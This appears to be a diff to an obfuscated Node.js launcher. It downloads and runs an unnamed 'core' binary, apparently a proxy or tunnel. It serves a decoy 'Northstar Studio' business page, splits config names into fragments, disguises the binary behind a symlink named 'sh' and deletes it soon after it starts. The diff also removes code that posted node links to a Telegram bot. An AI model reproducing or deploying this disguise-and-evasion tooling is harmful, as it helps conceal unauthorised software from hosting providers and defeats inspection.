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'
+function ensureHtml() {
+  if (
+    CORE !== ['se', 'rv', 'ws'].join('') &&
+    ['true', '1', 'yes', 'on'].includes(
+      String(CONFIG[['DISA', 'BLE_', 'WEB'].join('')] || 'false')
+        .trim()
+        .toLowerCase()
+    )
+  )
+    return
+  const e = path.join(here, ['inde', 'x.ht', 'ml'].join(''))
+  try {
+    if (fs.statSync(e).isFile()) return
+  } catch {}
+  try {
+    fs.writeFileSync(e, require('zlib').gunzipSync(Buffer.from(_HTML, 'base64')))
+  } catch {}
+}
+if (_staticMode) {
+  ;((CONFIG[['DISA', 'BLE_', 'WEB'].join('')] = 'false'), ensureHtml())
+  const e = (r) => {
+      const i = String(r || '').trim()
+      return /^\d+$/.test(i) && +i >= 1 && +i <= 65535 ? +i : 0
+    },
+    t = e(CONFIG.PORT) || e(CONFIG.SERVER_PORT) || 3e3
+  let n = `<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Northstar Studio</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",Arial,sans-serif;color:#1c2430;background:#f7f8fa;line-height:1.6}
+header{display:flex;justify-content:space-between;align-items:center;padding:20px 6vw;background:#fff;border-bottom:1px solid #e6e9ee}
+.logo{font-size:20px;font-weight:700;letter-spacing:.4px}
+.logo span{color:#2f6fed}
+nav a{color:#4a5568;text-decoration:none;margin-left:28px;font-size:15px}
+nav a:hover{color:#2f6fed}
+.hero{padding:96px 6vw 80px;text-align:center;background:linear-gradient(180deg,#fff,#f7f8fa)}
+.hero h1{font-size:44px;line-height:1.2;font-weight:700;max-width:760px;margin:0 auto 20px}
+.hero p{font-size:18px;color:#5b6779;max-width:620px;margin:0 auto 36px}
+.btn{display:inline-block;background:#2f6fed;color:#fff;text-decoration:none;padding:13px 32px;border-radius:8px;font-size:16px;font-weight:600}
+.btn:hover{background:#2459c4}
+.cards{display:flex;gap:24px;flex-wrap:wrap;justify-content:center;padding:64px 6vw;max-width:1100px;margin:0 auto}
+.card{background:#fff;border:1px solid #e6e9ee;border-radius:12px;padding:32px 28px;flex:1 1 260px;max-width:340px}
+.card h3{font-size:18px;margin-bottom:10px}
+.card p{color:#5b6779;font-size:15px}
+footer{text-align:center;padding:36px 6vw;color:#8a94a6;font-size:14px;border-top:1px solid #e6e9ee;background:#fff}
+@media(max-width:640px){.hero h1{font-size:32px}nav{display:none}}
+</style>
+</head>
+<body>
+<header>
+<div class="logo">Northstar<span>.</span></div>
+<nav><a href="#">Services</a><a href="#">Work</a><a href="#">About</a><a href="#">Contact</a></nav>
+</header>
+<section class="hero">
+<h1>We build digital products that move business forward</h1>
+<p>Northstar Studio is a small team of designers and engineers crafting web experiences for growing companies.</p>
+<a class="btn" href="#">Start a project</a>
+</section>
+<section class="cards">
+<div class="card"><h3>Web Design</h3><p>Clean, fast, conversion-focused websites tailored to your brand and your customers.</p></div>
+<div class="card"><h3>Development</h3><p>Reliable engineering with modern tooling, from landing pages to full web applications.</p></div>
+<div class="card"><h3>Support</h3><p>Ongoing maintenance, monitoring and improvements so your site keeps performing.</p></div>
+</section>
+<footer>&copy; 2026 Northstar Studio. All rights reserved.</footer>
+</body>
+</html>
+`
+  try {
+    n = fs.readFileSync(path.join(here, ['inde', 'x.ht', 'ml'].join('')), 'utf8')
+  } catch {}
+  const o = http.createServer((r, i) => {
+    const s = (r.url || '/').split('?')[0]
+    s === '/' || s === '/index.html'
+      ? (i.writeHead(200, { 'Content-Type': 'text/html; charset=utf-8', 'Content-Length': Buffer.byteLength(n) }),
+        i.end(r.method === 'HEAD' ? void 0 : n))
+      : (i.writeHead(404, { 'Content-Type': 'text/html; charset=utf-8' }),
+        i.end('<!doctype html><html lang="en"><head><meta charset="utf-8"><title>404 Not Found</title></head><body><h1>Not Found</h1></body></html>'))
+  })
+  ;(o.on('error', (r) => console.error(`[web] server error: ${r.message}`)), o.listen(t, () => _log(`[web] static server listening on ${t}`)))
+  return
+}
+const execDir = pickExecDir()
+let coreDownloaded = !1,
+  coreClearFiles = []
+{
+  const e = ensureCore(CORE, execDir)
+  ;((BIN_PATH = e.path), (coreDownloaded = e.downloaded))
+}
+ensureHtml()
+let chosenFilePath = null
+;['FIL', 'E_P', 'ATH'].join('') in CONFIG &&
+  !CONFIG[['FIL', 'E_P', 'ATH'].join('')] &&
+  execDir &&
+  execDir !== path.join(here, ['.c', 'ac', 'he'].join('')) &&
+  (chosenFilePath = execDir)
+let EXEC_PATH = BIN_PATH
+function stageCore() {
+  coreClearFiles = coreDownloaded ? [BIN_PATH] : []
+  try {
+    fs.chmodSync(BIN_PATH, fs.statSync(BIN_PATH).mode | 73)
+  } catch {}
+  if (!probeExecDir(path.dirname(BIN_PATH))) {
+    if (!execDir) return (console.error(`ERROR: ${BIN_PATH} is not executable and no writable+executable dir found`), !1)
+    const e = path.join(execDir, _randName(execDir))
     try {
-      let e = (await ve({ headers: {} }, !0)).trim()
-      Buffer.from(e, 'base64').toString('utf8').includes('://') || (e = '\u65E0\u53EF\u7528\u94FE\u63A5\uFF0C\u8BF7\u68C0\u67E5\u914D\u7F6E')
-      const r = '*ws-node\u8282\u70B9\u63A8\u9001\u901A\u77E5*\n```' + e + '```'
-      ;(await K('https://api.telegram.org/bot' + Se + '/sendMessage', {
-        method: 'POST',
-        body: new URLSearchParams({ chat_id: Ee, text: r, parse_mode: 'Markdown' }).toString(),
-        headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
-        timeout: 1e4,
-        maxBytes: 1048576
-      }),
-        O('Nodes sent to TG successfully'))
+      ;(fs.copyFileSync(BIN_PATH, e),
+        fs.chmodSync(e, 493),
+        _log(`[launcher] ${CORE} not executable in place, copied to ${e}`),
+        (BIN_PATH = e),
+        coreClearFiles.includes(e) || coreClearFiles.push(e))
     } catch (t) {
-      ;((ce = !1), console.error('Failed to send nodes to TG: ' + (t.message || t)))
+      return (console.error(`ERROR: cannot stage executable copy: ${t.message}`), !1)
     }
   }
+  EXEC_PATH = BIN_PATH
+  try {
+    const e = execDir || path.join(here, ['.c', 'ac', 'he'].join(''))
+    fs.mkdirSync(e, { recursive: !0 })
+    const t = path.join(e, 'sh')
+    let n = null
+    try {
+      n = fs.lstatSync(t)
+    } catch {}
+    ;(n && n.isSymbolicLink() && fs.readlinkSync(t) !== BIN_PATH && (fs.unlinkSync(t), (n = null)),
+      n || fs.symlinkSync(BIN_PATH, t),
+      fs.realpathSync(t) === fs.realpathSync(BIN_PATH) && (EXEC_PATH = t))
+  } catch {}
+  return !0
 }
-$e.listen(x, () => {
-  ;(O(
-    `[boot] node=${process.version} wsPath=/${M} subPath=/${ge} hours=${C ? C.label + ' CST' : 'disabled (24h)'} idle=${ye}ms tcpTimeout=${Be}ms dohTTL=${Ie}ms`
-  ),
-    O(`Server is running on ${x}`),
-    Ue().catch(() => {}),
-    Kt().catch(() => {}))
-})
+stageCore() || process.exit(1)
+function envValue(e) {
+  return e === null ? '' : typeof e == 'boolean' ? (e ? 'true' : 'false') : String(e)
+}
+const env = { ...process.env }
+;(delete env[['APP', '_PA', 'TH'].join('')], delete env[['APP', '_NA', 'ME'].join('')], delete env[['CO', 'RE'].join('')])
+for (const [e, t] of Object.entries(CONFIG))
+  t !== '' && ![['WEB', '_PO', 'RT'].join(''), ['CO', 'RE'].join(''), ['APP', '_PA', 'TH'].join(''), ['APP', '_NA', 'ME'].join('')].includes(e)
+    ? (env[e] = envValue(t))
+    : t === '' &&
+      ![['WEB', '_PO', 'RT'].join(''), ['CO', 'RE'].join(''), ['APP', '_PA', 'TH'].join(''), ['APP', '_NA', 'ME'].join('')].includes(e) &&
+      delete env[e]
+env[['SHO', 'W_L', 'OG'].join('')] = _showLog ? 'true' : 'false'
+for (const e of [['DISA', 'BLE_', 'NZ'].join(''), ['DISA', 'BLE_', 'ARGO'].join(''), ['SHO', 'W_L', 'OG'].join(''), ['CLEA', 'R_CA', 'CHE'].join('')])
+  if (env[e] !== void 0) {
+    const t = String(env[e]).trim().toLowerCase()
+    ;['true', '1', 'yes', 'on'].includes(t) ? (env[e] = 'true') : ['false', '0', 'no', 'off'].includes(t) && (env[e] = 'false')
+  }
+;(env[['UU', 'ID'].join('')] || (console.error('ERROR: UUID config error'), process.exit(2)),
+  /^[0-9a-fA-F]{8}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{4}-[0-9a-fA-F]{12}$/.test(env[['UU', 'ID'].join('')]) ||
+    (console.error('ERROR: UUID config error'), process.exit(2)),
+  chosenFilePath &&
+    ((env[['FIL', 'E_P', 'ATH'].join('')] = chosenFilePath), _log(`[launcher] .cache not writable/executable, FILE_PATH=${chosenFilePath}`)))
+const _validPort = (e) => {
+  const t = String(e || '').trim()
+  return /^\d+$/.test(t) && parseInt(t, 10) >= 1 && parseInt(t, 10) <= 65535 ? parseInt(t, 10) : 0
+}
+;((env[['WEB', '_PO', 'RT'].join('')] = String(_validPort(CONFIG.PORT) || _validPort(CONFIG.SERVER_PORT) || 3e3)),
+  delete env.PORT,
+  delete env.SERVER_PORT)
+const CLEAR_CACHE = env[['CLEA', 'R_CA', 'CHE'].join('')] === void 0 ? !0 : env[['CLEA', 'R_CA', 'CHE'].join('')] === 'true'
+function scheduleCoreClear(e) {
+  if (!CLEAR_CACHE || !coreClearFiles.length) return
+  const t = coreClearFiles.slice()
+  setTimeout(() => {
+    if (e.exitCode === null)
+      for (const n of t)
+        try {
+          ;(fs.unlinkSync(n), _log(`[launcher] CLEAR_CACHE: removed downloaded core ${n}`))
+        } catch {}
+  }, 5e3).unref()
+}
+function restageCoreIfMissing() {
+  if (fs.existsSync(BIN_PATH)) return !0
+  _log('[launcher] core file missing (CLEAR_CACHE), re-downloading...')
+  const e = ensureCore(CORE, execDir, !0)
+  return e ? ((BIN_PATH = e.path), (coreDownloaded = e.downloaded), stageCore()) : !1
+}
+const MAX_FAILS = 3,
+  STABLE_RESET = 300
+let child = null,
+  terminating = 0
+for (const [e, t] of [
+  ['SIGINT', 2],
+  ['SIGTERM', 15]
+])
+  process.on(e, () => {
+    if (terminating) {
+      if (child && child.exitCode === null)
+        try {
+          child.kill('SIGKILL')
+        } catch {}
+      process.exit(128 + t)
+    }
+    ;((terminating = t),
+      child && child.exitCode === null && !child.killed
+        ? (child.kill('SIGTERM'),
+          setTimeout(() => {
+            try {
+              child.kill('SIGKILL')
+            } catch {}
+          }, 1e4).unref())
+        : child || process.exit(128 + t))
+  })
+function runOnce(e) {
+  return restageCoreIfMissing()
+    ? new Promise((t) => {
+        let n = !1
+        const o = (i) => {
+          n || ((n = !0), t(i))
+        }
+        let r
+        try {
+          r = spawn(EXEC_PATH, process.argv.slice(2), { env, cwd: here })
+        } catch (i) {
+          ;(e.push(`failed to exec ${BIN_PATH}: ${i.message}`), o(1))
+          return
+        }
+        ;((child = r), scheduleCoreClear(r))
+        for (const i of [r.stdout, r.stderr]) {
+          let s = ''
+          ;(i.setEncoding('utf8'),
+            i.on('data', (a) => {
+              ;(_showLog && process.stdout.write(a), (s += a), s.length > 65536 && (s = s.slice(-8192)))
+              let c
+              for (
+                ;
+                (c = s.indexOf(`
+`)) >= 0;
+              )
+                (e.push(s.slice(0, c).replace(/\r$/, '')), e.length > 40 && e.shift(), (s = s.slice(c + 1)))
+            }),
+            i.on('end', () => {
+              s && (e.push(s), e.length > 40 && e.shift())
+            }))
+        }
+        ;(r.on('error', (i) => {
+          ;(e.push(`failed to exec ${BIN_PATH}: ${i.message}`), o(1))
+        }),
+          r.on('exit', (i) => {
+            ;(setTimeout(() => {
+              for (const s of [r.stdout, r.stderr])
+                try {
+                  s.destroy()
+                } catch {}
+            }, 500).unref(),
+              o(i === null ? 1 : i))
+          }))
+      })
+    : (e.push('core re-download failed'), Promise.resolve(1))
+}
+const sleep = (e) => new Promise((t) => setTimeout(t, e * 1e3))
+;(async () => {
+  let e = 0
+  for (;;) {
+    terminating && process.exit(128 + terminating)
+    const t = Date.now(),
+      n = [],
+      o = await runOnce(n)
+    ;((child = null), terminating && process.exit(128 + terminating))
+    const r = (Date.now() - t) / 1e3
+    ;(o === 0 && r >= STABLE_RESET && process.exit(0),
+      r >= STABLE_RESET && (e = 0),
+      (e += 1),
+      console.error(`[guard] core exited code=${o} after ${r.toFixed(0)}s (${e}/${MAX_FAILS}), last output:`))
+    for (const s of n.slice(-10)) console.error(`[guard]   ${s}`)
+    e >= MAX_FAILS && (console.error('[guard] fuse blown, giving up'), process.exit(o > 0 ? o : 1))
+    const i = 5 * 2 ** (e - 1)
+    console.error(`[guard] restarting in ${i}s`)
+    for (let s = 0; s < i && !terminating; s += 0.2) await sleep(0.2)
+  }
+})()
